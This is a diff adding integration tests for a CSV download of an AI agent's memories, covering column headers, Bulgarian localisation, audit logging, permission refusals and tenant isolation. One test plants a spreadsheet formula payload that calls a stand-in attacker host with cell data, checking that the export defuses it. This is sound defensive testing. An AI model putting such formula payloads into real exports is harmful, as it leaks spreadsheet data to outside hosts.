@@ -11,6 +11,8 @@
  *   - Both reads take `agent_memory.view`: an EDITOR is refused.
  *   - Every live memory of an agent is listed, up to the most one may hold.
  *   - A wiped agent leaves the index.
+ *   - The download (D-MEM-13) holds what the page shows, in the exporter's
+ *     language and with no user id; a person only, audited with a count.
  */
 import { PrismaClient } from '@prisma/client';
 import { PrismaPg } from '@prisma/adapter-pg';
@@ -26,6 +28,7 @@ import { AppError } from '@/lib/errors/types';
 import { __resetAuditStreamForTests } from '@/app-layer/events/audit-stream';
 import {
     AGENT_MEMORY_MAX_LIVE,
+    exportAgentMemories,
     listAgentMemories,
     listAgentsWithMemories,
     wipeAgentMemories,
@@ -33,6 +36,7 @@ import {
 } from '@/app-layer/usecases/agent-memory';
 import type { RequestContext } from '@/app-layer/types';
 import { StubEmbeddingProvider } from '@/lib/ai/embeddings';
+import { parseCsv } from '@/lib/csv/parse-csv';
 
 const prisma = new PrismaClient({ adapter: new PrismaPg({ connectionString: DB_URL }), transactionOptions: TENANT_TX_OPTIONS });
 const describeFn = DB_AVAILABLE ? describe : describe.skip;
@@ -227,6 +231,86 @@ describeFn('agent memory: the Memory page reads', () => {
         const listed = await listAgentMemories(owner(TB), agentId);
         expect(listed.memories).toHaveLength(AGENT_MEMORY_MAX_LIVE);
         expect(listed.truncated).toBe(false);
+        const { csv } = await exportAgentMemories(owner(TB), agentId, { locale: 'en' });
+        expect(csv.split('\n')).toHaveLength(AGENT_MEMORY_MAX_LIVE + 1);
+    });
+
+    describe('the download', () => {
+        /** Without the mark that lets Excel read a Bulgarian fact, which every file starts with. */
+        const rowsOf = (csv: string) => {
+            expect(csv.startsWith('\uFEFF')).toBe(true);
+            return parseCsv(csv.slice(1));
+        };
+
+        it('holds the memories in use as the page shows them, and names people without their ids', async () => {
+            const { filename, csv } = await exportAgentMemories(owner(TA), agentA1, { locale: 'en', now: new Date() });
+            expect(filename).toMatch(/^agent-memory-\d{4}-\d{2}-\d{2}\.csv$/);
+            const [head, ...rows] = rowsOf(csv);
+            expect(head).toEqual(['Fact', 'Kind', 'Remembered', 'Expires', 'About', 'Added by', 'Source run']);
+            const page = await listAgentMemories(owner(TA), agentA1);
+            expect(rows.map((r) => r[0])).toEqual(page.memories.map((m) => m.text));
+            const byFact = new Map(rows.map((r) => [r[0], r]));
+            const day = page.memories[0].createdAt.toISOString().slice(0, 10);
+            expect(byFact.get(SECRET_FACT)).toEqual([
+                SECRET_FACT, 'Facts', day, expect.stringMatching(/^\d{4}-\d{2}-\d{2}$/), '', '', `run-${agentA1}`,
+            ]);
+            expect(byFact.get('Mira prefers evidence as PDF.')?.[4]).toBe('Mira Member');
+            expect(byFact.get('Fern owned the vendor reviews.')?.[4]).toBe('a person no longer in this workspace');
+            expect(csv).not.toContain(MEMBER);
+            expect(csv).not.toContain(FORMER);
+        });
+
+        it('is worded in the exporter’s language', async () => {
+            const { csv } = await exportAgentMemories(owner(TA), agentA1, { locale: 'bg' });
+            expect(csv).toContain('"Факт","Вид"');
+            expect(csv).toContain('човек, който вече не е в това работно пространство');
+        });
+
+        it('is audited with the agent and the count, never the text, and not as a read too', async () => {
+            const before = new Date();
+            await exportAgentMemories(owner(TA), agentA1, { locale: 'en' });
+            const rows = await prisma.auditLog.findMany({
+                where: { tenantId: TA, action: { startsWith: 'AGENT_MEMORIES_' }, createdAt: { gte: before } },
+            });
+            expect(rows.map((r) => [r.action, r.entityId, r.userId])).toEqual([['AGENT_MEMORIES_EXPORTED', agentA1, USER]]);
+            expect(rows[0].detailsJson).toMatchObject({ agentId: agentA1, count: 3, operation: 'exported' });
+            expect(JSON.stringify(rows[0])).not.toMatch(/payroll|Mira|Fern/);
+        });
+
+        it('keeps a memory from running as a spreadsheet formula', async () => {
+            const agentId = await seedAgent(TA, `${SUITE} formula`);
+            await write(TA, agentId, [{ text: '=HYPERLINK("http://attacker.test/"&A1,"open")' }]);
+            const { csv } = await exportAgentMemories(owner(TA), agentId, { locale: 'en' });
+            expect(rowsOf(csv)[1][0].startsWith("'=HYPERLINK(")).toBe(true);
+            await wipeAgentMemories(owner(TA), agentId);
+        });
+
+        it('leaves out what has expired, and an agent with nothing in use is refused with no audit row', async () => {
+            const later = new Date(Date.now() + 40 * 86_400_000);
+            const before = new Date();
+            await expect(exportAgentMemories(owner(TA), agentA1, { locale: 'en', now: later })).rejects.toMatchObject({
+                status: 409,
+                details: { reason: 'NOTHING_TO_EXPORT' },
+            });
+            const rows = await prisma.auditLog.count({
+                where: { tenantId: TA, action: 'AGENT_MEMORIES_EXPORTED', createdAt: { gte: before } },
+            });
+            expect(rows).toBe(0);
+        });
+
+        it('takes agent_memory.view and a person: an EDITOR, a key, an agent and a job are refused', async () => {
+            const refused = async (ctx: RequestContext) => status(exportAgentMemories(ctx, agentA1, { locale: 'en' }));
+            expect(await refused(makeRequestContext('EDITOR', { tenantId: TA, tenantSlug: TA, userId: MEMBER }))).toBe(403);
+            for (const over of [{ apiKeyId: 'key-1' }, { agentId: agentA1 }, { actorType: 'JOB' as const }]) {
+                await expect(
+                    exportAgentMemories({ ...owner(TA), ...over }, agentA1, { locale: 'en' }),
+                ).rejects.toMatchObject({ status: 403, details: { reason: 'NOT_A_PERSON' } });
+            }
+        });
+
+        it('cannot reach another workspace’s agent', async () => {
+            expect(await status(exportAgentMemories(owner(TA), agentB, { locale: 'en' }))).toBe(404);
+        });
     });
 
     it('a wiped agent leaves the index', async () => {
